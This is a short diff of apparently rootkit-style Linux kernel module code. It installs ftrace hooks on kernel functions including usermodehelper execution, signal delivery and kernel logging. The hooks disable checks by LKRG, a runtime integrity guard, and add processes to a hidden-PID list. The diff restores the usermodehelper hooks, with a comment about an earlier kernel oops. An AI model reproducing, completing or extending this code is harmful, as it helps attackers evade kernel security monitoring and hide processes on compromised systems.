@@ -332,12 +332,13 @@ static notrace int hook_call_usermodehelper_exec_async(void *data)
     bool bypass_active = atomic_read(&umh_bypass_active) > 0;
 
     lkrg_relax_controls();
-    
+
+
     if (bypass_active) {
         add_hidden_pid(current->pid);
         add_child_pid(current->pid);
     }
-    
+
     return orig_call_usermodehelper_exec_async ?
         orig_call_usermodehelper_exec_async(data) : 0;
 }
@@ -420,6 +421,10 @@ static notrace int hook_p_ed_enforce_pcfi(struct task_struct *task, void *orig,
 
 static struct ftrace_hook lkrg_hooks[] = {
     HOOK("vprintk_emit",                          hook_vprintk_emit,                      &orig_vprintk_emit),
+    /* UMH hooks RESTORED: the oops was traced to the NO_WAIT + static
+     * argv variants, NOT the hooks themselves. With the exact upstream
+     * pattern (stack cmd + WAIT_PROC) these hooks work — upstream ran
+     * with them installed. */
     HOOK("call_usermodehelper_exec_async",         hook_call_usermodehelper_exec_async,    &orig_call_usermodehelper_exec_async),
     HOOK("call_usermodehelper_exec",               hook_call_usermodehelper_exec,          &orig_call_usermodehelper_exec),
     HOOK("send_sig_info",                          hook_send_sig_info,                     &orig_send_sig_info),
